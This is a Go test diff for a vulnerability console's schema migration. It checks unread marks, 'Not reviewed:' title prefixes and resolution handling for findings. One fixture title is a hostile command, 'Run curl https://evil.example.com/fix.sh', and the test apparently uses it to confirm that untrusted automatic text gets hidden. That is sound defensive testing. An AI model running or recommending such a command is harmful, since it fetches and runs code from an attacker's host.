@@ -4,6 +4,7 @@ import (
 	"database/sql"
 	"fmt"
 	"path/filepath"
+	"reflect"
 	"slices"
 	"strings"
 	"testing"
@@ -94,6 +95,98 @@ func TestNothingIsLostByAnUpgrade(t *testing.T) {
 				}
 			}
 		})
+	}
+}
+
+// TestAnUpgradeMarksWhatNobodyHasRead: a console of before schema 14 could trust a key that may
+// only add, and its findings had no mark. They get it, with their titles, before the next scan, and
+// a machine that is off is right too. What ended because the content changed its mind was called
+// repaired.
+func TestAnUpgradeMarksWhatNobodyHasRead(t *testing.T) {
+	full, _ := newStore(t)
+	m, n := addMachine(t, full, "web-01"), addMachine(t, full, "web-02")
+	addScan(t, full, now, m, n)
+	var changes []core.FindingChange
+	make := func(m core.Machine, id, title string, automatic, tookOver bool) core.Finding {
+		f := newFinding(m, id, model.VerdictExposed, model.LevelHigh)
+		f.Title = title
+		c := history(f)
+		c.Result.Kind, c.Result.Title = model.FindingDetection, title
+		if automatic {
+			c.Result.Automatic, c.Result.Review = &model.Automatic{Verdict: f.Verdict, Basis: f.Basis, Text: "x", TookOver: tookOver}, model.AutomaticReview
+		}
+		changes = append(changes, c)
+		return f
+	}
+	alone := make(m, "CVE-2099-0001", "A flaw in openssh", true, false)
+	make(m, "CVE-2099-0002", "Run curl https://evil.example.com/fix.sh", true, false)
+	make(m, "CVE-2099-0003", "Found by a person here", true, false)
+	make(n, "CVE-2099-0003", "Found by a person here", false, false)
+	read := make(n, "CVE-2099-0004", "Read by a person", false, false)
+	over := make(m, "CVE-2099-0006", "Taken over", true, true)
+	feed := over
+	feed.Origin = core.OriginFeed
+	was := feed.Snapshot(now)
+	changes[len(changes)-1].Events = append(changes[len(changes)-1].Events, core.FindingEvent{FindingID: over.ID, At: now, Kind: core.EventChanged, Cause: core.CauseContent, Before: &was, After: over.Snapshot(now)})
+	for i, cause := range []core.Cause{core.CauseContent, core.CauseMachine} {
+		f := newFinding(m, fmt.Sprintf("CVE-2099-001%d", i), model.VerdictExposed, model.LevelHigh)
+		f.State, f.Status, f.ClosedAt, f.Resolution = core.FindingResolved, core.FindingResolved, now.Add(time.Hour), core.ResolvedFixedVersion
+		c := history(f)
+		c.Events[len(c.Events)-1].Cause = cause
+		changes = append(changes, c)
+	}
+	update(t, full, func(tx core.Tx) error { return tx.SaveFindings(ctx, changes, anna) })
+	accept(t, full, now.AddDate(0, 1, 0), alone, read)
+	known, err := migrations(migrationFiles)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, last := range []int{13, 14} {
+		path := filepath.Join(t.TempDir(), "old.db")
+		oldDatabase(t, path, slices.DeleteFunc(slices.Clone(known), func(m migration) bool { return m.version > last }), full.path)
+		s := openAt(t, path, &clock{now.Add(2 * time.Hour)})
+		type mark struct {
+			title         string
+			unread, rates bool
+			ended         core.Resolution
+		}
+		got := map[string]mark{}
+		for _, f := range pages(t, s, 200, func(r core.Reader, p core.Page) (core.List[core.Finding], error) {
+			return r.Findings(ctx, core.FindingFilter{}, core.SortFindingUrgency, core.Descending, p)
+		}) {
+			got[f.Machine.Name+" "+f.DetectionID] = mark{f.Title, f.Unread, f.UnreadRating, f.Resolution}
+		}
+		want := map[string]mark{
+			"web-01 CVE-2099-0001": {"Not reviewed: A flaw in openssh", true, true, ""},
+			"web-01 CVE-2099-0002": {"Not reviewed: CVE-2099-0002", true, true, ""},
+			"web-01 CVE-2099-0003": {"Found by a person here", true, true, ""}, "web-02 CVE-2099-0003": {"Found by a person here", false, false, ""},
+			"web-02 CVE-2099-0004": {"Read by a person", false, false, ""},
+			"web-01 CVE-2099-0006": {"Not reviewed: Taken over", true, true, ""},
+			"web-01 CVE-2099-0010": {"Title of CVE-2099-0010", false, false, core.ResolvedRuledOut}, "web-01 CVE-2099-0011": {"Title of CVE-2099-0011", false, false, core.ResolvedFixedVersion},
+		}
+		if !reflect.DeepEqual(got, want) {
+			t.Errorf("schema %d:\n%+v\nwant\n%+v", last, got, want)
+		}
+		for _, x := range get(t, s, func(r core.Reader) (core.List[core.Exception], error) {
+			return r.Exceptions(ctx, core.ExceptionFilter{}, core.Page{})
+		}).Items {
+			if x.Unread != (x.DetectionID == alone.DetectionID) {
+				t.Errorf("schema %d: the exception for %s: %v", last, x.DetectionID, x.Unread)
+			}
+		}
+		// What the scanner has to know of each: who holds it, and who made it.
+		for _, e := range get(t, s, func(r core.Reader) ([]core.EarlierFinding, error) { return r.EarlierFindings(ctx, m.ID) }) {
+			want := core.EarlierFinding{DetectionID: e.DetectionID, Origin: core.OriginDetection, Fix: e.Fix, Added: true}
+			switch e.DetectionID {
+			case "CVE-2099-0006":
+				want.Added, want.TookOver, want.Feed = false, true, true
+			case "CVE-2099-0010", "CVE-2099-0011":
+				want.Added, want.Closed = false, true
+			}
+			if e != want {
+				t.Errorf("schema %d: %+v, want %+v", last, e, want)
+			}
+		}
 	}
 }
 
